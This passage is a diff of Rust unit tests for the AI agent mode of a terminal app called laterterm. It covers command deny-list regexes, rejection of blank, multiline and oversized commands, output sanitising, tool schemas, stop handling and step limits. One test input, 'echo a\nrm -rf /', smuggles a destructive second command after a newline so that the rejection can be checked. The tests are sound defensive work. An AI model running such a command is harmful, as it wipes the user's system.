+    /// 追加黑名单载入剔除：语法坏的正则「休眠」（不阻塞其余规则），其余照常
+    /// 编译。空串是合法正则（匹配一切）——正常到不了这里（配置 sanitize 剔空），
+    /// 万一到达也是 fail-safe 方向（全量转人工确认）。
+    #[test]
+    fn compile_deny_patterns_drops_bad_regex() {
+        let compiled = compile_deny_patterns(&["E(R?".into(), "*bad".into(), "rm\\b".into()]);
+        assert_eq!(compiled.len(), 1, "两条坏正则应被剔除");
+        assert!(compiled[0].is_match("rm x"));
+        assert!(compile_deny_patterns(&[]).is_empty());
+    }
+
+    /// 执行前置硬约束（§4.2）：空白/多行/超长一律拒绝且定案文本说人话；
+    /// 单行与恰好上限长度放行。按**字符**计（多字节命令不因字节膨胀误杀）。
+    #[test]
+    fn tool_command_hard_constraint_rejects_blank_multiline_and_oversize() {
+        assert_eq!(tool_command_hard_constraint("ls -la"), None);
+
+        // 空/纯空白拒绝：send_text 恒补 \n，空命令落 PTY = 替用户按裸回车
+        // （可能执行掉停驻输入行的半截命令）
+        for command in ["", " ", "\t", "   \t  "] {
+            assert_eq!(
+                tool_command_hard_constraint(command),
+                Some(TOOL_COMMAND_BLANK_RESULT.into()),
+                "空白命令 {command:?} 应拒绝"
+            );
+        }
+
+        // 单行硬约束：\n 与 \r 都算换行（防多行文本落 PTY 连续执行多条命令）
+        for command in ["echo a\nrm -rf /", "echo a\rb", "echo a\r\nb"] {
+            assert_eq!(
+                tool_command_hard_constraint(command),
+                Some(TOOL_COMMAND_MULTILINE_RESULT.into()),
+                "{command:?} 应拒绝"
+            );
+        }
+
+        // 长度上限：恰好上限放行、超一字符拒绝；按字符计数（中文不双罚）
+        let at_limit = "x".repeat(MAX_TOOL_COMMAND_CHARS);
+        assert_eq!(tool_command_hard_constraint(&at_limit), None);
+        let over = "x".repeat(MAX_TOOL_COMMAND_CHARS + 1);
+        match tool_command_hard_constraint(&over) {
+            Some(reason) => assert!(reason.contains("过长"), "定案文本应说明原因: {reason}"),
+            None => panic!("超长命令应拒绝"),
+        }
+        let multibyte = "中".repeat(MAX_TOOL_COMMAND_CHARS + 1);
+        assert!(
+            tool_command_hard_constraint(&multibyte).is_some(),
+            "字符计数：多字节命令同样受上限约束"
+        );
+    }
+
+    /// 三份工具 JSON Schema（§4.1）：可解析、形如对象 schema，且字段口径与
+    /// 执行器硬约束对齐（timeout 上限 60 = AiToolsSettings 钳制上限）。
+    #[test]
+    fn tool_definitions_schemas_parse_and_match_executor_contract() {
+        let defs = tool_definitions();
+        assert_eq!(
+            defs.iter().map(|def| def.name.as_str()).collect::<Vec<_>>(),
+            ["run_command", "read_terminal", "list_panes"],
+            "工具名是协议线形与执行分派的双重键，顺序钉死"
+        );
+        for def in &defs {
+            let schema: serde_json::Value = serde_json::from_str(&def.parameters_json)
+                .unwrap_or_else(|error| panic!("schema {} 必须是合法 JSON: {error}", def.name));
+            assert_eq!(
+                schema["type"], "object",
+                "{}: 顶层须为对象 schema",
+                def.name
+            );
+            assert!(
+                schema["properties"].is_object(),
+                "{}: 必须声明 properties",
+                def.name
+            );
+            assert!(
+                def.description.chars().count() > 8,
+                "{}: 描述不能是空话",
+                def.name
+            );
+        }
+
+        let run: serde_json::Value = serde_json::from_str(&defs[0].parameters_json).unwrap();
+        assert_eq!(
+            run["required"],
+            serde_json::json!(["command"]),
+            "run_command 必填 command"
+        );
+        assert_eq!(run["properties"]["command"]["type"], "string");
+        assert_eq!(run["properties"]["pane_id"]["type"], "integer");
+        assert_eq!(
+            run["properties"]["timeout_secs"]["maximum"],
+            serde_json::json!(60),
+            "timeout 上限须与配置钳制一致（双钳取 min）"
+        );
+        assert_eq!(
+            run["properties"]["timeout_secs"]["minimum"],
+            serde_json::json!(1)
+        );
+
+        let read: serde_json::Value = serde_json::from_str(&defs[1].parameters_json).unwrap();
+        assert_eq!(read["properties"]["pane_id"]["type"], "integer");
+        assert!(read.get("required").is_none(), "read_terminal 无必填");
+
+        let list: serde_json::Value = serde_json::from_str(&defs[2].parameters_json).unwrap();
+        assert_eq!(list["properties"], serde_json::json!({}), "list_panes 无参");
+    }
+
+    /// 输出定稿（§4.2 截取段）：消毒 C0/ESC/双向符；24k 钳制且截断事实
+    /// 原样告知；备用屏文本常量与「非 error」口径随行（文案集中一处）。
+    #[test]
+    fn tool_output_clamp_sanitizes_clamps_and_labels_truncation() {
+        // C0（\x07 BEL、\x1b ESC）与双向符剔除，可见字符保留
+        assert_eq!(clamp_tool_output("ab\u{7}cd\u{1b}ef"), "abcdef");
+        assert_eq!(clamp_tool_output("a\u{202E}reversed"), "areversed");
+        // 未超限原样
+        assert_eq!(clamp_tool_output("构建完成"), "构建完成");
+        // 恰好 24k 不加标注
+        let at_limit = "x".repeat(MAX_CONTEXT_CHARS);
+        assert_eq!(clamp_tool_output(&at_limit), at_limit);
+        // 超限：截到 24k + 截断告知（模型必须知道这不是全部输出）
+        let over = format!("{at_limit}TAIL");
+        let clamped = clamp_tool_output(&over);
+        assert!(
+            clamped.starts_with(&at_limit) && clamped.ends_with("…[输出已截断]"),
+            "截断事实必须原样告知模型"
+        );
+        assert_eq!(
+            clamped.chars().count(),
+            MAX_CONTEXT_CHARS + "…[输出已截断]".chars().count() + 1
+        );
+        // 备用屏定案文本常量（回路驱动器按它落 result_text，is_error=false）
+        assert!(ALT_SCREEN_RESULT_TEXT.contains("备用屏"));
+    }
+
+    /// 配置节 default 往返（app 侧可见性口径；区间/剔除细则在 config crate
+    /// 单测钉死）：旧文件缺 `[ai_tools]` 整节兜底默认（代理模式必须默认关），
+    /// 显式值经 TOML 往返不丢。
+    #[test]
+    fn ai_tools_settings_section_defaults_and_roundtrip() {
+        use laterterm_config::{AiToolsSettings, Settings};
+
+        assert_eq!(
+            Settings::default().ai_tools,
+            AiToolsSettings::default(),
+            "Settings 默认 = AiToolsSettings 默认"
+        );
+        assert!(
+            !AiToolsSettings::default().agent_enabled,
+            "代理模式必须默认关"
+        );
+        assert!(
+            AiToolsSettings::default().auto_read_terminal,
+            "发送时自动附带终端默认开（读取无副作用）"
+        );
+
+        // 旧文件缺整节 → 容器级 serde(default) 补齐（零迁移）
+        let legacy: Settings = toml::from_str("[appearance]\nfont_size = 14.0\n").unwrap();
+        assert_eq!(legacy.ai_tools, AiToolsSettings::default());
+
+        // 显式值（开启态 + 追加规则）经 toml 往返不丢
+        let customized = AiToolsSettings {
+            agent_enabled: true,
+            max_steps: 7,
+            command_timeout_secs: 45,
+            deny_patterns: vec!["^cargo\\s+publish".into()],
+            auto_read_terminal: false,
+        };
+        let settings = Settings {
+            ai_tools: customized.clone(),
+            ..Default::default()
+        };
+        let body = toml::to_string_pretty(&settings).unwrap();
+        assert!(body.contains("[ai_tools]"), "{body}");
+        assert!(body.contains("agent_enabled = true"), "{body}");
+        let loaded: Settings = toml::from_str(&body).unwrap();
+        assert_eq!(loaded.ai_tools, customized);
+    }
+
+    // —— 500ms 静默轮询等待环（§4.2；TestAppContext 假时钟确定性驱动） ——
+
+    /// 构造前注入默认 StartupSettings（ai_cmd_execution 模块同款）。
+    fn inject_default_startup_settings(cx: &mut TestAppContext) {
+        cx.set_global(crate::StartupSettings(laterterm_config::Settings::default()));
+    }
+
+    /// 推进假时钟直到等待环定态（上限 12 拍防挂死）：advance_clock 让
+    /// executor 定时器就绪（不跑任务），run_until_parked 跑就绪任务。
+    fn drive_until_outcome(
+        workspace: &gpui::Entity<WorkspaceView>,
+        rx: &flume::Receiver<ToolWaitOutcome>,
+        cx: &mut TestAppContext,
+    ) -> ToolWaitOutcome {
+        for _ in 0..12 {
+            cx.executor()
+                .advance_clock(std::time::Duration::from_millis(500));
+            cx.run_until_parked();
+            if let Ok(outcome) = rx.try_recv() {
+                return outcome;
+            }
+        }
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        panic!("等待环 12 拍内未定态");
+    }
+
+    /// 停止位已置 → 首拍即 Stopped（不回发不续发）；停止位未置且短超时 →
+    /// 按拍数口径在 ceil(timeout/500ms) 拍后 TimedOut（携带最后一次采样）。
+    #[gpui::test]
+    fn tool_wait_poll_reports_stopped_and_timeout(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let pane = workspace.read_with(cx, |view, _| view.test_first_pane_id());
+
+        // 停止位已置：首拍退出
+        let (tx, rx) = flume::unbounded();
+        workspace.update(cx, |_view, cx| {
+            let stop = Arc::new(AtomicBool::new(true));
+            cx.spawn(async move |this, cx| {
+                let outcome = WorkspaceView::test_poll_tool_output(
+                    this,
+                    pane,
+                    std::time::Duration::from_secs(30),
+                    stop,
+                    cx,
+                )
+                .await;
+                let _ = tx.send(outcome);
+            })
+            .detach();
+        });
+        assert_eq!(
+            drive_until_outcome(&workspace, &rx, cx),
+            ToolWaitOutcome::Stopped,
+            "停止位已置的等待必须立即退出（不回发不续发）"
+        );
+
+        // 停止位未置：短超时（700ms = 2 拍）后 TimedOut
+        let (tx, rx) = flume::unbounded();
+        workspace.update(cx, |_view, cx| {
+            let stop = Arc::new(AtomicBool::new(false));
+            cx.spawn(async move |this, cx| {
+                let outcome = WorkspaceView::test_poll_tool_output(
+                    this,
+                    pane,
+                    std::time::Duration::from_millis(700),
+                    stop,
+                    cx,
+                )
+                .await;
+                let _ = tx.send(outcome);
+            })
+            .detach();
+        });
+        assert!(
+            matches!(
+                drive_until_outcome(&workspace, &rx, cx),
+                ToolWaitOutcome::TimedOut(_)
+            ),
+            "墙钟超时应折 TimedOut（携带最后一次采样）"
+        );
+
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+}
+
+// ───────── AI 代理模式回路与活动卡（二期步骤 4，ai-tools-design §6） ─────────
+
+mod ai_agent_loop {
+    use crate::workspace::{
+        AiCommand, AiContextBlock, AiContextKind, AiMessage, AiStreamState, AiToolActivity,
+        AiToolStatus, PaneId, WorkspaceView, extract_commands,
+    };
+    use gpui::TestAppContext;
+    use laterterm_ai::{AiStreamEvent, ChatRole, ToolCallRequest};
+    use std::path::PathBuf;
+
+    /// 构造前注入默认 StartupSettings（既有 gpui 模块同款：防本机残留
+    /// settings.toml 令断言机器态假红）。
+    fn inject_default_startup_settings(cx: &mut TestAppContext) {
+        cx.set_global(crate::StartupSettings(laterterm_config::Settings::default()));
+    }
+
+    /// 临时目录（进程号隔离；断言完成后整体清理）。
+    fn temp_dir(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!(
+            "laterterm-workspace-ai-loop-test-{name}-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    /// 一张活动卡（测试最小构造：call_id/名称/状态可变）。
+    fn activity(call_id: &str, name: &str, status: AiToolStatus) -> AiToolActivity {
+        AiToolActivity {
+            call_id: call_id.into(),
+            name: name.into(),
+            arguments_json: format!(r#"{{"command":"{call_id} 原文参数"}}"#),
+            summary: format!("{call_id} 摘要"),
+            target: Some(PaneId(1)),
+            status,
+            result_text: (status == AiToolStatus::Done || status == AiToolStatus::Failed)
+                .then(|| format!("{call_id} 结果")),
+            result_error: matches!(
+                status,
+                AiToolStatus::Failed
+                    | AiToolStatus::Denied
+                    | AiToolStatus::Stopped
+                    | AiToolStatus::Ignored
+                    | AiToolStatus::Overflow
+            ),
+            output_excerpt: None,
+        }
+    }
+
+    /// 带七种终态活动卡（Running 兜底算第七种）的助手回合。
+    fn assistant_with_activities() -> AiMessage {
+        AiMessage::Assistant {
+            text: "我来跑一下".into(),
+            thinking: String::new(),
+            error: None,
+            commands: Some(
+                extract_commands("我来跑一下")
+                    .into_iter()
+                    .map(|command| AiCommand {
+                        command,
+                        executed_on: None,
+                    })
+                    .collect(),
+            ),
+            tool_calls: vec![
+                activity("call-run", "run_command", AiToolStatus::Running),
+                activity("call-done", "run_command", AiToolStatus::Done),
+                activity("call-fail", "run_command", AiToolStatus::Failed),
+                activity("call-deny", "run_command", AiToolStatus::Denied),
+                activity("call-stop", "run_command", AiToolStatus::Stopped),
+                activity("call-skip", "list_panes", AiToolStatus::Ignored),
+                activity("call-cap", "read_terminal", AiToolStatus::Overflow),
+            ],
+        }
+    }
+
+    // —— 投影配对不变量（§6.2，纯函数层） ——
+
+    /// 七种终态每卡恰一条 Tool 消息、逐个 call_id 配对；assistant 侧
+    /// tool_calls 投影 arguments_json **原文**（summary 不反推参数）。
+    #[test]
+    fn projection_pairs_every_terminal_state_exactly_once() {
+        use crate::workspace::ai_assistant_ui_build_request_messages_for_test;
+        let messages = vec![
+            AiMessage::User {
+                text: "帮我看下磁盘".into(),
+                attachments: Vec::new(),
+            },
+            assistant_with_activities(),
+        ];
+        let wire = ai_assistant_ui_build_request_messages_for_test(&messages, true);
+        // system + user + assistant + 7 条 Tool（Running 也有防御配对）
+        assert_eq!(wire.len(), 10, "{wire:?}");
+        let assistant = &wire[2];
+        assert_eq!(assistant.role, ChatRole::Assistant);
+        assert_eq!(assistant.tool_calls.len(), 7, "assistant 侧每卡一条调用");
+        for (call, card) in assistant.tool_calls.iter().zip(
+            match &messages[1] {
+                AiMessage::Assistant { tool_calls, .. } => tool_calls,
+                _ => unreachable!(),
+            }
+            .iter(),
+        ) {
+            assert_eq!(call.id, card.call_id);
+            assert_eq!(call.name, card.name);
+            assert_eq!(
+                call.arguments_json, card.arguments_json,
+                "assistant 侧投影必须是 arguments_json 原文"
+            );
+        }
+        // Tool 消息逐个配对（顺序一致、id 逐一相等、无缺失无多余）
+        let tool_messages = &wire[3..];
+        assert_eq!(tool_messages.len(), 7);
+        for (message, card) in tool_messages.iter().zip(
+            match &messages[1] {
+                AiMessage::Assistant { tool_calls, .. } => tool_calls,
+                _ => unreachable!(),
+            }
+            .iter(),
+        ) {
+            assert_eq!(message.role, ChatRole::Tool, "{message:?}");
+            assert_eq!(
+                message.tool_call_id.as_deref(),
+                Some(card.call_id.as_str()),
+                "每个非 Running 卡恰一条配对消息"
+            );
+        }
+    }
+
+    /// is_error 与 content 按投影表（§6.2 定死）：Done=false+result_text；
+    /// Failed=true+result_text；Denied/Stopped/Ignored/Overflow=true+定案
+    /// 常量；Running 兜底取 Stopped 常量**同一串**（兜底与正常定态恒同串）。
+    #[test]
+    fn projection_is_error_and_content_follow_table() {
+        use crate::workspace::{
+            TOOL_DENIED_RESULT_TEXT, TOOL_IGNORED_RESULT_TEXT, TOOL_OVERFLOW_RESULT_TEXT,
+            TOOL_STOPPED_RESULT_TEXT, ai_assistant_ui_projection_for_test,
+        };
+        let cases: Vec<(AiToolActivity, String, bool)> = vec![
+            (
+                {
+                    let mut card = activity("c1", "run_command", AiToolStatus::Done);
+                    card.result_text = Some("total 0".into());
+                    card
+                },
+                "total 0".into(),
+                false,
+            ),
+            (
+                {
+                    let mut card = activity("c2", "run_command", AiToolStatus::Failed);
+                    card.result_text = Some("等待输出超时（30 秒）".into());
+                    card
+                },
+                "等待输出超时（30 秒）".into(),
+                true,
+            ),
+            (
+                activity("c3", "run_command", AiToolStatus::Denied),
+                TOOL_DENIED_RESULT_TEXT.into(),
+                true,
+            ),
+            (
+                activity("c4", "run_command", AiToolStatus::Stopped),
+                TOOL_STOPPED_RESULT_TEXT.into(),
+                true,
+            ),
+            (
+                activity("c5", "list_panes", AiToolStatus::Ignored),
+                TOOL_IGNORED_RESULT_TEXT.into(),
+                true,
+            ),
+            (
+                activity("c6", "read_terminal", AiToolStatus::Overflow),
+                TOOL_OVERFLOW_RESULT_TEXT.into(),
+                true,
+            ),
+            // Running 兜底：Stopped 同串（停止同步置卡后不可达，纯防御）
+            (
+                activity("c7", "run_command", AiToolStatus::Running),
+                TOOL_STOPPED_RESULT_TEXT.into(),
+                true,
+            ),
+        ];
+        for (index, (card, content, is_error)) in cases.into_iter().enumerate() {
+            let (projected, flag) = ai_assistant_ui_projection_for_test(&card);
+            assert_eq!(projected, content, "第 {index} 张卡 content 不符投影表");
+            assert_eq!(flag, is_error, "第 {index} 张卡 is_error 不符投影表");
+        }
+    }
+
+    /// OpenAI 线形 tool 消息无 is_error 字段（§3.1 R7：协议外字段恒省略，
+    /// Azure 等严格端点拒未知参数；失败语义由 content 承载）。走真实请求
+    /// 组装断言 wire 字节。
+    #[test]
+    fn openai_tool_messages_never_carry_is_error_field() {
+        use crate::workspace::ai_assistant_ui_build_request_messages_for_test;
+        let messages = vec![assistant_with_activities()];
+        let wire = ai_assistant_ui_build_request_messages_for_test(&messages, true);
+        let config = laterterm_config::AiConfig {
+            model: "gpt-4o-mini".into(),
+            ..Default::default()
+        };
+        let body = laterterm_ai::request_body_with_tools(&config, &wire, &[]).unwrap();
+        let parsed: serde_json::Value = serde_json::from_slice(&body).unwrap();
+        for message in parsed["messages"].as_array().unwrap() {
+            if message["role"] == "tool" {
+                // 键序随 serde_json feature（preserve_order 下为声明序），
+                // 按集合断言：只允许三键，绝无 is_error
+                let mut keys: Vec<&str> = message
+                    .as_object()
+                    .unwrap()
+                    .keys()
+                    .map(String::as_str)
+                    .collect();
+                keys.sort_unstable();
+                assert_eq!(
+                    keys,
+                    vec!["content", "role", "tool_call_id"],
+                    "tool 消息线形只允许三键，实际：{keys:?}"
+                );
+                assert!(
+                    message.get("is_error").is_none(),
+                    "is_error 不得出现在 OpenAI 线形: {message}"
+                );
+            }
+        }
+        // assistant 侧 tool_calls 线形：id/name/arguments 三键齐全
+        let assistant = parsed["messages"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .find(|message| message["role"] == "assistant" && message.get("tool_calls").is_some())
+            .expect("assistant 带 tool_calls 线形");
+        let first = &assistant["tool_calls"][0];
+        assert_eq!(first["type"], "function");
+        assert_eq!(first["function"]["name"], "run_command");
+        assert!(first["function"]["arguments"].is_string());
+    }
+
+    /// 重发回放一致性：同一会话任何一轮重发投影恒等（全量重发语义）；
+    /// 且 Running→Stopped 置卡前后投影逐字节相同（兜底与定态同串的等价
+    /// 形态——停止同步置卡因此不产生 wire 漂移）。
+    #[test]
+    fn replay_projection_is_stable_and_running_stopped_swaps_are_wire_identical() {
+        use crate::workspace::ai_assistant_ui_build_request_messages_for_test;
+        let messages = vec![
+            AiMessage::User {
+                text: "看下服务".into(),
+                attachments: vec![AiContextBlock {
+                    kind: AiContextKind::Terminal { pane_id: PaneId(3) },
+                    title: "zsh".into(),
+                    text: "up".into(),
+                    truncated: false,
+                }],
+            },
+            assistant_with_activities(),
+            AiMessage::User {
+                text: "继续".into(),
+                attachments: Vec::new(),
+            },
+        ];
+        let first = ai_assistant_ui_build_request_messages_for_test(&messages, true);
+        let again = ai_assistant_ui_build_request_messages_for_test(&messages, true);
+        assert_eq!(first, again, "同会话重发投影必须逐消息相等");
+
+        // Running 卡同步置 Stopped（stop_ai_stream 的置卡规则）：wire 不变
+        let mut stopped_messages = messages.clone();
+        if let AiMessage::Assistant { tool_calls, .. } = &mut stopped_messages[1] {
+            for card in tool_calls.iter_mut() {
+                if card.status == AiToolStatus::Running {
+                    card.status = AiToolStatus::Stopped;
+                    card.result_text = Some(crate::workspace::TOOL_STOPPED_RESULT_TEXT.into());
+                    card.result_error = true;
+                }
+            }
+        }
+        let after_stop = ai_assistant_ui_build_request_messages_for_test(&stopped_messages, true);
+        assert_eq!(
+            first, after_stop,
+            "Running→Stopped 置卡不得改变任何一轮重发的 wire（同 call_id 恒一致）"
+        );
+
+        // 空正文 + 活动卡非空的回合必须回发（配对前提，§6.2 三处之一）
+        let mut textless = vec![AiMessage::User {
+            text: "跑".into(),
+            attachments: Vec::new(),
+        }];
+        if let AiMessage::Assistant { tool_calls, .. } = &mut assistant_with_activities() {
+            let mut card_assistant = tool_calls.clone();
+            for card in card_assistant.iter_mut() {
+                card.call_id = format!("t-{}", card.call_id);
+            }
+            textless.push(AiMessage::Assistant {
+                text: String::new(),
+                thinking: String::new(),
+                error: None,
+                commands: Some(Vec::new()),
+                tool_calls: card_assistant,
+            });
+        } else {
+            unreachable!()
+        }
+        let wire = ai_assistant_ui_build_request_messages_for_test(&textless, true);
+        assert_eq!(
+            wire.len(),
+            10,
+            "system + user + assistant + 7 Tool: {wire:?}"
+        );
+        assert_eq!(wire[2].role, ChatRole::Assistant);
+        assert!(wire[2].content.is_empty(), "纯工具回合正文为空也必须回发");
+        assert_eq!(wire[3].role, ChatRole::Tool);
+    }
+
+    // —— 空回合判定三处之二/三 + 停止同步置卡（gpui：真实 WorkspaceView） ——
+
+    /// 停止纯工具回合：占位不被 pop（审计轨迹保留），Running 卡**同步**置
+    /// Stopped（不等 500ms 等待任务），尾注「已停止」；纯空回合仍照旧 pop。
+    #[gpui::test]
+    fn stop_keeps_tool_turn_and_syncs_running_cards_to_stopped(cx: &mut TestAppContext) {
+        use crate::workspace::TOOL_STOPPED_RESULT_TEXT;
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        // 纯工具回合（无正文）+ Running 卡
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "跑一下".into(),
+                attachments: Vec::new(),
+            });
+            let mut assistant = assistant_with_activities();
+            if let AiMessage::Assistant { text, .. } = &mut assistant {
+                text.clear();
+            }
+            if let AiMessage::Assistant { commands, .. } = &mut assistant {
+                *commands = None;
+            }
+            view.test_ai_messages_mut().push(assistant);
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: true,
+                tool_steps: 3,
+                awaiting_confirm: None,
+            });
+        });
+        workspace.update(cx, |view, cx| view.test_stop_ai_stream(cx));
+        workspace.read_with(cx, |view, _| {
+            assert_eq!(
+                view.test_ai_messages().len(),
+                2,
+                "活动卡非空的回合不得被停止 pop 删除（审计轨迹）"
+            );
+            let activities = view.test_ai_activities(1).expect("活动卡应保留");
+            // 只有 Running 卡被同步置 Stopped；已定态卡保持原样（不重写事实）
+            assert_eq!(
+                activities[0].status,
+                AiToolStatus::Stopped,
+                "Running 卡应被同步置 Stopped: {activities:?}"
+            );
+            assert_eq!(
+                activities[0].result_text.as_deref(),
+                Some(TOOL_STOPPED_RESULT_TEXT)
+            );
+            assert!(activities[0].result_error);
+            assert_eq!(activities[1].status, AiToolStatus::Done, "已定态卡不动");
+            assert_eq!(activities[3].status, AiToolStatus::Denied);
+            let streaming = view.test_ai_streaming();
+            assert!(streaming.is_none(), "停止后回合应封板");
+        });
+
+        // 对照：真空回合（无正文无活动卡）仍被 pop（一期口径不回归）
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::Assistant {
+                text: String::new(),
+                thinking: String::new(),
+                error: None,
+                commands: None,
+                tool_calls: Vec::new(),
+            });
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: true,
+                tool_steps: 0,
+                awaiting_confirm: None,
+            });
+        });
+        workspace.update(cx, |view, cx| view.test_stop_ai_stream(cx));
+        workspace.read_with(cx, |view, _| {
+            assert_eq!(view.test_ai_messages().len(), 2, "真空回合应照旧移除占位");
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    /// Done{tool_calls 为空} 在带活动卡的回合上不算「响应为空」（§6.2 空回合
+    /// 判定三处之二）：活动卡已承载本回合产出，尾注不落。
+    #[gpui::test]
+    fn done_without_tool_calls_on_tool_turn_is_not_empty_response(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "跑一下".into(),
+                attachments: Vec::new(),
+            });
+            // 纯工具回合（正文/思考段/围栏卡全空）：旧判定会误标「响应为空」
+            let mut assistant = assistant_with_activities();
+            if let AiMessage::Assistant {
+                text,
+                thinking,
+                commands,
+                ..
+            } = &mut assistant
+            {
+                text.clear();
+                thinking.clear();
+                *commands = None;
+            }
+            view.test_ai_messages_mut().push(assistant);
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: true,
+                tool_steps: 7,
+                awaiting_confirm: None,
+            });
+        });
+        workspace.update(cx, |view, cx| {
+            view.test_apply_ai_events(
+                vec![AiStreamEvent::Done {
+                    stop_reason: None,
+                    usage: None,
+                    tool_calls: Vec::new(),
+                }],
+                cx,
+            );
+        });
+        workspace.read_with(cx, |view, _| {
+            let activities = view.test_ai_activities(1).expect("活动卡应保留");
+            assert_eq!(activities.len(), 7);
+            assert!(view.test_ai_streaming().is_none(), "终止事件后回合应封板");
+            // 尾注不落「响应为空」：活动卡承载了本回合产出
+            let text = match view.test_ai_messages().last() {
+                Some(AiMessage::Assistant { error, .. }) => error.clone(),
+                _ => None,
+            };
+            assert_ne!(
+                text.as_deref(),
+                Some("响应为空"),
+                "带活动卡的回合不得标「响应为空」"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    /// 泵回合归属（停止后重发的竞态防线）：世代过期（旧泵滞留、新回合已
+    /// 装配）的批次整批丢弃且旧泵退场——旧流 Delta 不得误拼新正文、旧
+    /// Failed 不得误封板新回合；当前世代泵照常消费。apply 的 is_none()
+    /// 防线只覆盖「新回合未起」窗口，本测试钉住起后的窗口。
+    #[gpui::test]
+    fn ai_pump_drops_stale_turn_events_and_consumes_current(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        // 模拟「停止旧回合后已发新回合」：世代 2、新回合在途、占位正文空
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "新问题".into(),
+                attachments: Vec::new(),
+            });
+            view.test_ai_messages_mut().push(AiMessage::Assistant {
+                text: String::new(),
+                thinking: String::new(),
+                error: None,
+                commands: None,
+                tool_calls: Vec::new(),
+            });
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: false,
+                tool_steps: 0,
+                awaiting_confirm: None,
+            });
+            view.test_set_ai_turn_epoch(2);
+        });
+        // 旧泵（世代 1）持旧 channel：读线程滞留的最后一行到达后发出的
+        // Delta 与 Failed（代理读超时等）
+        workspace.update(cx, |view, cx| {
+            let (tx_old, rx_old) = flume::unbounded();
+            view.test_set_ai_events(rx_old);
+            view.test_start_ai_pump(1, cx);
+            tx_old
+                .send(AiStreamEvent::Delta {
+                    text: "旧流泄漏".into(),
+                })
+                .unwrap();
+            tx_old
+                .send(AiStreamEvent::Failed {
+                    message: "流中断：旧".into(),
+                })
+                .unwrap();
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                view.test_ai_streaming().is_some(),
+                "旧流 Failed 不得封板新回合"
+            );
+            match view.test_ai_messages().last() {
+                Some(AiMessage::Assistant { text, error, .. }) => {
+                    assert!(
+                        !text.contains("旧流泄漏"),
+                        "旧流 Delta 不得拼进新正文: {text:?}"
+                    );
+                    assert_ne!(
+                        error.as_deref(),
+                        Some("流中断：旧"),
+                        "旧流 Failed 不得落新回合尾注"
+                    );
+                }
+                other => panic!("应有 Assistant 占位: {other:?}"),
+            }
+        });
+        // 对照：当前世代（2）泵照常消费
+        workspace.update(cx, |view, cx| {
+            let (tx_new, rx_new) = flume::unbounded();
+            view.test_set_ai_events(rx_new);
+            view.test_start_ai_pump(2, cx);
+            tx_new
+                .send(AiStreamEvent::Delta {
+                    text: "新流正文".into(),
+                })
+                .unwrap();
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            match view.test_ai_messages().last() {
+                Some(AiMessage::Assistant { text, .. }) => {
+                    assert!(text.contains("新流正文"), "当前世代泵应照常消费: {text:?}");
+                }
+                other => panic!("应有 Assistant 占位: {other:?}"),
+            }
+            assert!(view.test_ai_streaming().is_some(), "当前流不得被误封板");
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+    }
+
+    /// 步数熔断（§6.4）：tool_steps + N > max_steps → 全部落 Overflow 卡 +
+    /// 上限尾注 + 回路终止（不 spawn 驱动器：在途态清空即断言）。
+    #[gpui::test]
+    fn step_overflow_fuses_loop_and_marks_cards(cx: &mut TestAppContext) {
+        use crate::workspace::TOOL_OVERFLOW_RESULT_TEXT;
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        workspace.update(cx, |view, _cx| {
+            view.test_ai_messages_mut().push(AiMessage::User {
+                text: "跑".into(),
+                attachments: Vec::new(),
+            });
+            view.test_ai_messages_mut().push(AiMessage::Assistant {
+                text: String::new(),
+                thinking: String::new(),
+                error: None,
+                commands: None,
+                tool_calls: Vec::new(),
+            });
+            view.test_set_ai_streaming(AiStreamState {
+                config_name: "主力".into(),
+                agent_mode: true,
+                tool_steps: 13, // 默认上限 15：13 + 3 > 15 → 熔断
+                awaiting_confirm: None,
+            });
+        });
+        let calls: Vec<ToolCallRequest> = (0..3)
+            .map(|index| ToolCallRequest {
+                id: format!("call-{index}"),
+                name: "run_command".into(),
+                arguments_json: r#"{"command":"echo hi"}"#.into(),
+            })
+            .collect();
+        workspace.update(cx, |view, cx| {
+            view.test_apply_ai_events(
+                vec![AiStreamEvent::Done {
+                    stop_reason: None,
+                    usage: None,
+                    tool_calls: calls,
+                }],
+                cx,
+            );
+        });
+        workspace.read_with(cx, |view, _| {
+            let activities = view.test_ai_activities(1).expect("Overflow 卡应落账");
+            assert_eq!(activities.len(), 3);
+            assert!(
+                activities
+                    .iter()
+                    .all(|card| card.status == AiToolStatus::Overflow),
+                "超限整批落 Overflow（无配对断口）: {activities:?}"
+            );
+            assert_eq!(
+                activities[0].result_text.as_deref(),
+                Some(TOOL_OVERFLOW_RESULT_TEXT)
+            );
+            assert!(activities[0].result_error);
+            assert!(
